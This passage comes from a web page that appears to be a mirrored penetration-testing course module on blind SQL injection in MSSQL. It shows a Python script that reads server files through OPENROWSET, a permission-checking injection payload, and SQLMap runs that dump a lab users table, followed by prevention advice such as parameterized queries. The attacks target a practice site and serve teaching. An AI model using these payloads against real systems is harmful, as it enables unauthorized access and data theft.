+<p><img class="md-image" src="../../assets/media/5e/5e5969bb628fff22.webp" alt="Article on OPENROWSET (Transact-SQL) for SQL Server, Azure SQL Database, and Azure SQL Managed Instance. Highlighted text explains support for bulk operations using a BULK provider." width="887" height="525" loading="lazy" decoding="async" data-full="../../assets/media/5e/5e5969bb628fff22.webp" data-caption="Article on OPENROWSET (Transact-SQL) for SQL Server, Azure SQL Database, and Azure SQL Managed Instance. Highlighted text explains support for bulk operations using a BULK provider."></p>
+<p>The syntax looks like this. <code>SINGLE_CLOB</code> means the input will be stored as a <code>varchar</code>, other options are <code>SINGLE_BLOB</code> which stores data as <code>varbinary</code>, and <code>SINGLE_NCLOB</code> which uses <code>nvarchar</code>.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-comment">-- Get the length of a file</span>
+<span class="hljs-keyword">SELECT</span> LEN(BulkColumn) <span class="hljs-keyword">FROM</span> OPENROWSET(BULK <span class="hljs-string">'&lt;path&gt;'</span>, SINGLE_CLOB) <span class="hljs-keyword">AS</span> x
+
+<span class="hljs-comment">-- Get the contents of a file</span>
+<span class="hljs-keyword">SELECT</span> BulkColumn <span class="hljs-keyword">FROM</span> OPENROWSET(BULK <span class="hljs-string">'&lt;path&gt;'</span>, SINGLE_CLOB) <span class="hljs-keyword">AS</span> x
+</code></pre></div><h2 id="section-13-h2-2" class="anchored">Checking Permissions</h2>
+<p>All users can use <code>OPENROWSET</code>, but using <code>BULK</code> operations requires special privileges, specifically either <code>ADMINISTER BULK OPERATIONS</code> or <code>ADMINISTER DATABASE BULK OPERATIONS</code>. We can check if our user has these with the following query:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> <span class="hljs-built_in">COUNT</span>(<span class="hljs-operator">*</span>) <span class="hljs-keyword">FROM</span> fn_my_permissions(<span class="hljs-keyword">NULL</span>, <span class="hljs-string">'DATABASE'</span>) <span class="hljs-keyword">WHERE</span> permission_name <span class="hljs-operator">=</span> <span class="hljs-string">'ADMINISTER BULK OPERATIONS'</span> <span class="hljs-keyword">OR</span> permission_name <span class="hljs-operator">=</span> <span class="hljs-string">'ADMINISTER DATABASE BULK OPERATIONS'</span>;
+</code></pre></div><p>We'll be using <code>Aunt Maria's Donuts</code> again to practice in this section. We can run the query above like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">maria<span class="hljs-string">' AND (SELECT COUNT(*) FROM fn_my_permissions(NULL, '</span>DATABASE<span class="hljs-string">') WHERE permission_name = '</span>ADMINISTER BULK OPERATIONS<span class="hljs-string">' OR permission_name = '</span>ADMINISTER DATABASE BULK OPERATIONS<span class="hljs-string">')&gt;0;--
+</span></code></pre></div><p>Which should return the following response from the server:</p>
+<p><img class="md-image" src="../../assets/media/90/901a78179972b1d6.webp" alt="JSON viewer showing status: 'taken' with options to save, copy, collapse, and expand." width="956" height="300" loading="lazy" decoding="async" data-full="../../assets/media/90/901a78179972b1d6.webp" data-caption="JSON viewer showing status: 'taken' with options to save, copy, collapse, and expand."></p>
+<h2 id="section-13-h2-3" class="anchored">Reading via Boolean-based</h2>
+<p>Having confirmed that we have the necessary permissions, we can adapt the script we wrote in that section to dump file contents out by changing the queries being sent to the oracle.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">file_path = <span class="hljs-string">'C:\\Windows\\System32\\flag.txt'</span> <span class="hljs-comment"># Target file</span>
+
+<span class="hljs-comment"># Get the length of the file contents</span>
+length = <span class="hljs-number">1</span>
+<span class="hljs-keyword">while</span> <span class="hljs-keyword">not</span> oracle(<span class="hljs-string">f"(SELECT LEN(BulkColumn) FROM OPENROWSET(BULK '<span class="hljs-subst">{file_path}</span>', SINGLE_CLOB) AS x)=<span class="hljs-subst">{length}</span>"</span>):
+    length += <span class="hljs-number">1</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">f"[*] File length = <span class="hljs-subst">{length}</span>"</span>)
+
+<span class="hljs-comment"># Dump the file's contents</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"[*] File = "</span>, end=<span class="hljs-string">''</span>)
+<span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">1</span>, length + <span class="hljs-number">1</span>):
+    low = <span class="hljs-number">0</span>
+    high = <span class="hljs-number">127</span>
+    <span class="hljs-keyword">while</span> low &lt;= high:
+        mid = (low + high) // <span class="hljs-number">2</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"(SELECT ASCII(SUBSTRING(BulkColumn,<span class="hljs-subst">{i}</span>,1)) FROM OPENROWSET(BULK '<span class="hljs-subst">{file_path}</span>', SINGLE_CLOB) AS x) BETWEEN <span class="hljs-subst">{low}</span> AND <span class="hljs-subst">{mid}</span>"</span>):
+            high = mid -<span class="hljs-number">1</span>
+        <span class="hljs-keyword">else</span>:
+            low = mid + <span class="hljs-number">1</span>
+    <span class="hljs-built_in">print</span>(<span class="hljs-built_in">chr</span>(low), end=<span class="hljs-string">''</span>)
+    sys.<span class="hljs-property">stdout</span>.<span class="hljs-title function_ invoke__">flush</span>()
+<span class="hljs-built_in">print</span>()
+</code></pre></div><p>Running this script should result in the target file being dumped. Of course, this may take some time to run.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 fileRead.py 
+[*] File length = 37
+[*] File = &lt;SNIP&gt;
+</code></pre></div></div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Tools of the Trade<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-14-h2-1" class="anchored">SQLMap</h2>
+<p><a href="https://sqlmap.org/" target="_blank" rel="noopener noreferrer">SQLMap</a> is a very popular open-source pen-testing tool that automates the discovery and exploitation of SQL injections for many databases, including <code>MSSQL</code>.</p>
+<h4>Installation</h4>
+<p>SQLMap is a Python tool that can run on Windows, Linux, or macOS. It comes preinstalled on some distributions of Linux, such as <code>Kali</code> or <code>ParrotOS</code>.</p>
+<p>To install SQLMap, you simply:</p>
+<ol>
+<li>Download the latest version from the GitHub <a href="https://github.com/sqlmapproject/sqlmap/releases" target="_blank" rel="noopener noreferrer">releases</a> page.</li>
+<li>Unzip the archive</li>
+<li>Enter the directory and run <code>python3 sqlmap.py</code></li>
+</ol>
+<h4>Example: Aunt Maria's Donuts</h4>
+<p>To demonstrate the power of SQLMap, we will redo the <code>boolean-blind SQLi</code> attack on <code>Aunt Maria's Donuts</code>. First, we will run SQLMap against the <code>api/check-username.php</code> endpoint which we suspect/know is vulnerable to SQL injection.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; python .\sqlmap.py <span class="hljs-literal">-u</span> http://localhost/api/check<span class="hljs-literal">-username</span>.php?u=maria <span class="hljs-literal">-batch</span>
+        ___ 
+       __H__
+ ___ ___[<span class="hljs-type">.</span>]_____ ___ ___  {<span class="hljs-number">1.6</span>.<span class="hljs-number">6.12</span><span class="hljs-comment">#dev}    </span>
+|_ -| . [)]     | .<span class="hljs-string">'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user'</span>s responsibility to obey all applicable local, state and federal laws. Developers assume no liability and 
+are not responsible <span class="hljs-keyword">for</span> any misuse or damage caused by this program
+
+[*] starting <span class="hljs-selector-tag">@</span> <span class="hljs-number">17</span>:<span class="hljs-number">44</span>:<span class="hljs-number">16</span> /<span class="hljs-number">2022</span><span class="hljs-literal">-12-12</span>/
+
+[<span class="hljs-number">17</span>:<span class="hljs-number">44</span>:<span class="hljs-number">16</span>] [<span class="hljs-type">INFO</span>] testing connection to the target URL
+[<span class="hljs-number">17</span>:<span class="hljs-number">44</span>:<span class="hljs-number">16</span>] [<span class="hljs-type">INFO</span>] testing <span class="hljs-keyword">if</span> the target URL content is stable
+
+&lt;SNIP&gt;
+
+<span class="hljs-literal">---</span>
+<span class="hljs-keyword">Parameter</span>: u (GET)
+    <span class="hljs-built_in">Type</span>: boolean<span class="hljs-literal">-based</span> blind
+    Title: AND boolean<span class="hljs-literal">-based</span> blind - <span class="hljs-built_in">WHERE</span> or HAVING clause
+    Payload: u=maria<span class="hljs-string">' AND 8717=8717 AND '</span>tkQZ<span class="hljs-string">'='</span>tkQZ
+
+&lt;SNIP&gt;
+</code></pre></div><p>After a little while, <code>SQLMap</code> will print out that it successfully identified a <code>boolean-based SQLi</code> vulnerability and give us the <code>payload</code> it used. With a confirmed injection point, we can move on to listing all the databases by adding the <code>--dbs</code> flag.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; python .\sqlmap.py <span class="hljs-literal">-u</span> http://localhost/api/check<span class="hljs-literal">-username</span>.php?u=maria <span class="hljs-literal">-batch</span> <span class="hljs-literal">--dbs</span>
+
+&lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] fetching database names
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] fetching number of databases
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: <span class="hljs-number">6</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: amdonuts
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: master
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: model
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: msdb
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] resumed: tempdb
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">WARNING</span>] running <span class="hljs-keyword">in</span> a single<span class="hljs-literal">-thread</span> mode. Please consider usage of option <span class="hljs-string">'--threads'</span> <span class="hljs-keyword">for</span> faster <span class="hljs-keyword">data</span> retrieval
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] retrieved:
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">WARNING</span>] (case) time<span class="hljs-literal">-based</span> comparison requires reset of statistical model, please wait.............................. (done)
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">WARNING</span>] it is very important to not stress the network connection during usage of time<span class="hljs-literal">-based</span> payloads to prevent potential disruptions 
+
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">WARNING</span>] <span class="hljs-keyword">in</span> case of continuous <span class="hljs-keyword">data</span> retrieval problems you are advised to <span class="hljs-keyword">try</span> a <span class="hljs-keyword">switch</span> <span class="hljs-string">'--no-cast'</span> or <span class="hljs-keyword">switch</span> <span class="hljs-string">'--hex'</span>
+available databases [<span class="hljs-number">5</span>]:
+[*] amdonuts
+[*] master
+[*] model
+[*] msdb
+[*] tempdb
+
+[<span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span>] [<span class="hljs-type">INFO</span>] fetched <span class="hljs-keyword">data</span> logged to text files under <span class="hljs-string">'C:\Users\bill\AppData\Local\sqlmap\output\localhost'</span>
+
+[*] ending <span class="hljs-selector-tag">@</span> <span class="hljs-number">17</span>:<span class="hljs-number">55</span>:<span class="hljs-number">23</span> /<span class="hljs-number">2022</span><span class="hljs-literal">-12-12</span>/
+</code></pre></div><p>In the output above we can see that there are five databases on the server. Out of them all, <code>amdonuts</code> is the most interesting one to us. We can select this database and list the tables with the following command.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; python .\sqlmap.py <span class="hljs-literal">-u</span> http://localhost/api/check<span class="hljs-literal">-username</span>.php?u=maria <span class="hljs-literal">-batch</span> <span class="hljs-literal">-D</span> amdonuts <span class="hljs-literal">--tables</span>
+
+&lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span>] [<span class="hljs-type">INFO</span>] fetching tables <span class="hljs-keyword">for</span> database: amdonuts
+[<span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span>] [<span class="hljs-type">INFO</span>] fetching number of tables <span class="hljs-keyword">for</span> database <span class="hljs-string">'amdonuts'</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span>] [<span class="hljs-type">INFO</span>] resumed: <span class="hljs-number">1</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span>] [<span class="hljs-type">INFO</span>] resumed: dbo.users
+Database: amdonuts
+[<span class="hljs-number">1</span> <span class="hljs-type">table</span>]
++<span class="hljs-literal">-------</span>+
+| users |
++<span class="hljs-literal">-------</span>+
+
+[<span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span>] [<span class="hljs-type">INFO</span>] fetched <span class="hljs-keyword">data</span> logged to text files under <span class="hljs-string">'C:\Users\bill\AppData\Local\sqlmap\output\localhost'</span>
+
+[*] ending <span class="hljs-selector-tag">@</span> <span class="hljs-number">17</span>:<span class="hljs-number">57</span>:<span class="hljs-number">26</span> /<span class="hljs-number">2022</span><span class="hljs-literal">-12-12</span>/
+</code></pre></div><p>In this case, <code>users</code> is the only table in the database. We can dump it with the following command. Note that we excluded the <code>-batch</code> flag this time. This is because SQLMap will try to crack hashes by default, which I'm not interested in doing.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; python .\sqlmap.py <span class="hljs-literal">-u</span> http://localhost/api/check<span class="hljs-literal">-username</span>.php?u=maria <span class="hljs-literal">-D</span> amdonuts <span class="hljs-literal">-T</span> users <span class="hljs-literal">--dump</span>
+
+&lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">58</span>] [<span class="hljs-type">INFO</span>] fetching columns <span class="hljs-keyword">for</span> table <span class="hljs-string">'users'</span> <span class="hljs-keyword">in</span> database <span class="hljs-string">'amdonuts'</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: <span class="hljs-number">2</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: password
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: username
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] fetching entries <span class="hljs-keyword">for</span> table <span class="hljs-string">'users'</span> <span class="hljs-keyword">in</span> database <span class="hljs-string">'amdonuts'</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] fetching number of entries <span class="hljs-keyword">for</span> table <span class="hljs-string">'users'</span> <span class="hljs-keyword">in</span> database <span class="hljs-string">'amdonuts'</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: <span class="hljs-number">3</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">WARNING</span>] <span class="hljs-keyword">in</span> case of table dumping problems (e.g. column entry order) you are advised to rerun with <span class="hljs-string">'--force-pivoting'</span>
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: &lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: maria
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: &lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: admin
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: &lt;SNIP&gt;&lt;SNIP&gt;
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] resumed: bmdyy
+[<span class="hljs-number">17</span>:<span class="hljs-number">59</span>:<span class="hljs-number">59</span>] [<span class="hljs-type">INFO</span>] recognized possible password hashes <span class="hljs-keyword">in</span> column <span class="hljs-string">'password'</span>
+<span class="hljs-keyword">do</span> you want to store hashes to a temporary file <span class="hljs-keyword">for</span> eventual further processing with other tools [<span class="hljs-type">y</span>/<span class="hljs-type">N</span>] N
+<span class="hljs-keyword">do</span> you want to crack them via a dictionary<span class="hljs-literal">-based</span> attack? [<span class="hljs-type">Y</span>/<span class="hljs-type">n</span>/<span class="hljs-type">q</span>] n
+Database: amdonuts
+Table: users
+[<span class="hljs-number">3</span> <span class="hljs-type">entries</span>]
++<span class="hljs-literal">----------------------------------</span>+<span class="hljs-literal">----------</span>+
+| password                         | username |
++<span class="hljs-literal">----------------------------------</span>+<span class="hljs-literal">----------</span>+
+| ...SNIP...                       | maria    |
+| ...SNIP...                       | admin    |
+| ...SNIP...                       | bmdyy    |
++<span class="hljs-literal">----------------------------------</span>+<span class="hljs-literal">----------</span>+
+
+[<span class="hljs-number">18</span>:<span class="hljs-number">00</span>:<span class="hljs-number">02</span>] [<span class="hljs-type">INFO</span>] table <span class="hljs-string">'amdonuts.dbo.users'</span> dumped to CSV file <span class="hljs-string">'C:\Users\bill\AppData\Local\sqlmap\output\localhost\dump\amdonuts\users.csv'</span>
+[<span class="hljs-number">18</span>:<span class="hljs-number">00</span>:<span class="hljs-number">02</span>] [<span class="hljs-type">INFO</span>] fetched <span class="hljs-keyword">data</span> logged to text files under <span class="hljs-string">'C:\Users\bill\AppData\Local\sqlmap\output\localhost'</span>
+
+[*] ending <span class="hljs-selector-tag">@</span> <span class="hljs-number">18</span>:<span class="hljs-number">00</span>:<span class="hljs-number">02</span> /<span class="hljs-number">2022</span><span class="hljs-literal">-12-12</span>/
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: For more on SQLMap's blind injection options, you may refer to the <a href="https://academy.hackthebox.com/module/details/58" title="Tautan asli mengarah ke HTB Academy: /module/details/58" target="_blank" rel="noopener noreferrer">SQLMap Essentials</a> module.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>Preventing SQL Injection Vulnerabilities<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-15-h2-1" class="anchored">Input Validation / Sanitization</h2>
+<p><code>SQL injection</code> happens because developers create <code>dynamic queries using user input</code> that isn't properly sanitized. You (as a developer) should <code>always sanitize</code> user input, and if it is expected to match a certain form (e.g. email) then <code>validate</code>. The best mindset is to treat all user input as if it were dangerous.</p>
+<h2 id="section-15-h2-2" class="anchored">Parameterized Queries</h2>
+<p>Using <code>parameterized queries</code> is a very good way to avoid <code>SQLi</code> vulnerabilities, because you pass the query and variables <code>separately</code> allowing the server to understand what is code and what is data, regardless of user input.</p>
+<p>Here is an example of a vulnerable SQL query that concatenates user input into the query.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-variable">$sql</span> = <span class="hljs-string">"SELECT email FROM accounts WHERE username = '"</span> . <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>] . <span class="hljs-string">"'"</span>;
+<span class="hljs-variable">$stmt</span> = <span class="hljs-title function_ invoke__">sqlsrv_query</span>(<span class="hljs-variable">$conn</span>, <span class="hljs-variable">$sql</span>);
+<span class="hljs-variable">$row</span> = <span class="hljs-title function_ invoke__">sqlsrv_fetch_array</span>(<span class="hljs-variable">$stmt</span>, SQLSRV_FETCH_ASSOC);
+...
+<span class="hljs-title function_ invoke__">sqlsrv_free_stmt</span>(<span class="hljs-variable">$stmt</span>);  
+...
+</code></pre></div><p>This is how the same query would look like if it were <code>parameterized</code>. It's a small change, but it's the difference between <code>vulnerable</code> and <code>secure</code> code.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$sql</span> = <span class="hljs-string">"SELECT email FROM accounts WHERE username = ?"</span>;  
+<span class="hljs-variable">$stmt</span> = <span class="hljs-title function_ invoke__">sqlsrv_query</span>(<span class="hljs-variable">$conn</span>, <span class="hljs-variable">$sql</span>, <span class="hljs-keyword">array</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>])); 
+<span class="hljs-variable">$row</span> = <span class="hljs-title function_ invoke__">sqlsrv_fetch_array</span>(<span class="hljs-variable">$stmt</span>, SQLSRV_FETCH_ASSOC); 
+...
+<span class="hljs-title function_ invoke__">sqlsrv_free_stmt</span>(<span class="hljs-variable">$stmt</span>);  
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Even after all of this, we should still not completely trust all user-data stored in the db, as we may always miss something and the user may be able to store something malicious in the db. This is why it is also recommended to also apply sanitization/filtering on data output, especially when outputting user-generated data. This way, we prevent 2nd-level SQL attacks, which execute upon data output instead of data input.</p>
+    </div>
+</div>
+<h2 id="section-15-h2-3" class="anchored">MSSQL-Specific Precautions</h2>
+<p>Regarding MSSQL specifically, there are a couple of things you may want to do to prevent MSSQL-specific attacks.</p>
+<h4>Don't Run Queries as Sysadmin!</h4>
+<p>First and foremost, don't use <code>sa</code> to run your queries. More concretely, use an account with <a href="https://www.paloaltonetworks.com/cyberpedia/what-is-the-principle-of-least-privilege" target="_blank" rel="noopener noreferrer">as few privileges as possible</a>. Any extra privileges <code>can</code> and <code>will</code> be exploited by attackers who identify an <code>SQL injection</code>.</p>
+<p>This graphic (<a href="https://learn.microsoft.com/en-us/sql/relational-databases/security/authentication-access/database-level-roles?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">source</a>) highlights the built-in database roles in <code>MSSQL</code>. The <code>public</code> role is the default role and anything else is extra (although the roles <code>db_denydatareader</code> and <code>db_denydatawriter</code> actually <code>take away</code> privileges).
+<img class="md-image" src="../../assets/media/d7/d7b520c480a4de1b.webp" alt="Diagram of database level roles and permissions for SQL Server 2017, including db_owner, db_datareader, db_datawriter, db_accessadmin, db_securityadmin, db_backupoperator, and db_ddladmin roles." width="840" height="716" loading="lazy" decoding="async" data-full="../../assets/media/d7/d7b520c480a4de1b.webp" data-caption="Diagram of database level roles and permissions for SQL Server 2017, including db_owner, db_datareader, db_datawriter, db_accessadmin, db_securityadmin, db_backupoperator, and db_ddladmin roles."></p>
+<h4>Disable Dangerous Functions</h4>
+<p>You may want to disable dangerous functions for users who do not need them. For example, attackers can use <code>xp_dirtree</code> to leak NetNTLM hashes, and it's likely your website doesn't use this function, so you may want to <code>disable</code> it for the specific user your website uses to query the database.</p>
+<p>For example, to revoke <code>execution</code> privileges on <code>xp_dirtree</code> for all users with the <code>public</code> role, we would run this command:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">REVOKE</span> <span class="hljs-keyword">EXECUTE</span> <span class="hljs-keyword">ON</span> xp_dirtree <span class="hljs-keyword">TO</span> public
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: It is possible to completely disable functions like <code>xp_dirtree</code>, but this is <code>not</code> something you'd want to do, as the server itself uses this function.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-16" data-section="16"><div class="lesson-kicker">Bagian 16</div><h1>Skills Assessment<a class="anchor" href="#section-16" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>You have been hired by <code>Doner 4 You</code> to test their website for any vulnerabilities. You ask them what their tech stack is and they say HTML + CSS; seems legit 🤔.</p>
+<p><img class="md-image" src="../../assets/media/15/158878d12d0f5d3b.webp" alt="Doner 4 You webpage featuring posts with images and reviews of doner kebabs from various locations, with dates and descriptions." width="1054" height="865" loading="lazy" decoding="async" data-full="../../assets/media/15/158878d12d0f5d3b.webp" data-caption="Doner 4 You webpage featuring posts with images and reviews of doner kebabs from various locations, with dates and descriptions."></p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">16 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to MSSQL/SQL Server</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Introduction</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Interacting with MSSQL</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Introduction to Blind SQL Injection</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Introduction</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Example of Boolean-based SQLi</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Conclusion</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Identifying Boolean-based SQLi</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Scenario</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Investigating the &#39;Username Availability&#39; Check</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Confirming the SQL Injection Vulnerability</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Designing the Oracle</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Theory</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Practice</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Question</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Extracting Data</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Finding the Length</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Dumping the Characters</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Automating it</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Optimizing</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">The Need for Speed</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Bisection</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">SQL-Anding</a></li><li><a href="#section-6-h2-4" data-toc-link="section-6-h2-4">Further Optimization</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Identifying Time-based SQLi</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Scenario</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Playing with Headers</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Payloads</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Oracle Design</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Theory</a></li><li><a href="#section-8-h2-2" 